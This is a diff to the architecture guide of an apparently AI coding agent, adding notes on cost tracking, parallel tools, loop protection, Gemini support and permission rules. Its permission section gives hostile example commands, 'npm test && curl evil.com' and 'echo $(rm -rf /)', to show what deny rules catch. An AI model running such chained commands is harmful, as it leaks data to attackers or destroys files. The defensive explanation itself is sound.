@@ -48,13 +48,14 @@ flowchart TD
   CLI --> AGENT[agent.ts<br>the loop]
   AGENT --> MODELS[models.ts<br>picks a provider]
   MODELS --> CLAUDE[provider.ts<br>Claude]
-  MODELS --> OPENAI[openai.ts<br>OpenAI, OpenRouter, Ollama]
+  MODELS --> OPENAI[openai.ts<br>OpenAI, Gemini, OpenRouter, Ollama]
   AGENT --> PERM[permissions.ts<br>allow, ask or deny]
   AGENT --> TOOLS[tools/<br>read, edit, shell ...]
   AGENT --> SESSION[session.ts<br>saves history]
   AGENT --> LSP[lsp.ts<br>type errors]
   TOOLS --> SANDBOX[sandbox.ts<br>limits commands]
   MCP[mcp.ts<br>tools from other programs] --> AGENT
+  UI --> COST[cost.ts<br>token & USD estimates]
 ```
 
 | File | Job |
@@ -74,6 +75,7 @@ flowchart TD
 | `src/mcp.ts`, `src/lsp.ts` | Talk to MCP servers and language servers |
 | `src/mentions.ts` | `@file` search and attaching |
 | `src/ui/` | The screen: `store.ts` holds the data, `app.ts` draws it, `editor.ts` is the input line |
+| `src/cost.ts` | Per-model token pricing (Claude, Gemini, OpenAI, Ollama) and USD cost formatting for `/cost` and the status bar |
 
 ## 3. Follow one request from start to finish
 
@@ -142,6 +144,10 @@ A tool has a name, a description, a schema and a `prepare` function (`src/tools/
 
 Splitting `prepare` from `run` is what makes "show me first" possible.
 
+**Parallel vs sequential execution:** Read-only and independent tools (`read`, `glob`, `grep`, `webfetch`, `agent`) declare `parallel: true` and run up to 4 at a time (`MAX_PARALLEL = 4`). Mutating tools (`edit`, `write`, `shell`) run one-by-one so they never race on disk. A promise-chain mutex (`Gate` in `src/agent.ts`) ensures only one approval prompt appears on screen at a time even when 4 tools run concurrently.
+
+**Doom-loop protection:** If the model calls the exact same tool with the exact same arguments 3 times in a row (`DOOM_LOOP_LIMIT = 3`, compared via canonical key-sorted JSON), `Agent.execute` refuses to run it again and returns an error nudging the model to try a different strategy or ask the user.
+
 When a tool fails, the error text goes back to the model, which usually corrects itself. So error
 messages here tell it what to do next: "Read a.ts before changing it."
 
@@ -175,12 +181,12 @@ Details worth noticing in `permissions.ts`:
 
 - `npm test*` does not allow `npm test && curl evil.com`, because commands with `;`, `&&`, `|`, `$()` and
   similar are not covered by a partial allow rule.
+- `deny` rules inspect every sub-command inside compound chains (`&&`, `||`, `;`, `|`, newlines) **and** inside `$(...)`, backticks, and subshells `(...)` — so `echo $(rm -rf /)` is still caught by `deny: "rm *"`.
 - "Always" never covers `.env`, `.git`, `.wecode` or `wecode.json`.
 
 ### 4.5 Running commands, and the sandbox
 
-`process.ts` runs a program in its own **process group**, so stopping it also stops the programs it
-started. It keeps the start and the end of long output, since errors tend to be at the end.
+`process.ts` runs a program in its own **process group** (`detached: true`), so stopping it signals `-child.pid` and stops all child processes it spawned too. On timeout or `Esc` abort, it sends `SIGTERM` first (giving tools like `git` 250ms to remove lockfiles) before escalating to `SIGKILL`. It keeps the start and the end of long output, since errors tend to be at the end.
 
 Your API keys are removed from the environment of the commands it runs.
 
@@ -196,7 +202,10 @@ A command that needs more can ask with `outside_sandbox`, which is a separate qu
 ### 4.6 Providers and streaming
 
 `Provider` is a small interface: `stream` and `listModels`. The loop does not know which company it is
-talking to. History stays in Claude's format, and `toChat` in `openai.ts` converts it for others.
+talking to. History stays in Claude's format, and `toChat` in `openai.ts` converts it for OpenAI, Gemini (`generativelanguage.googleapis.com/v1beta/openai/`), OpenRouter, Ollama, and custom OpenAI-compatible servers.
+
+- **Vendor-specific tool metadata (`thought_signature`):** Gemini 3+ thinking models attach `extra_content.google.thought_signature` to streamed `tool_calls` and reject turn 2 with HTTP 400 if it isn't echoed back verbatim. `openai.ts` captures `extra_content` from streamed chunks and re-emits it in `toChat()`, while `provider.ts` strips it if a session switches back to Claude.
+- **Retry with backoff:** If a stream breaks off mid-reply (`BrokenReplyError`), `Agent.request()` retries up to 2 times with abort-aware backoff (`500ms`, `1000ms`).
 
 Replies arrive in pieces over **server-sent events**. We show pieces as they come, but act only on the
 complete reply, because a half-received tool call is dangerous.
@@ -220,12 +229,12 @@ Reasons a reply can end (`stop_reason`), all handled in `Agent.send`:
   order is fixed, the system prompt is stored with the session, and history is only added to.
 - **Compaction**: when a Claude conversation gets long, the API replaces old parts with a summary.
 
-The status bar shows the context size and how much of it came from the cache.
+The status bar shows the context size, how much of it came from the cache, and the estimated cumulative session cost (`src/cost.ts`). Type `/cost` for a full breakdown including helper agent tokens and cache hit percentage, or `/clear` to declutter the screen without losing conversation history.
 
 ### 4.8 Sessions
 
 Each session is a JSON file in `~/.local/share/wecode/sessions/`, saved after every message. It is
-written to a temporary file and then renamed, so a crash cannot leave half a file.
+written to a unique temporary file (`<id>.json.<pid>.<rand>.tmp`, mode `0600`) and then atomically renamed, so a crash or concurrent write cannot leave half a file. `Session.list()` skips any corrupted JSON files instead of crashing `/sessions`.
 
 If the program died in the middle of a tool call, `repair` adds the missing result. If the tool list
 has changed since (after an update), `adoptTools` removes old reasoning, because Claude ties reasoning
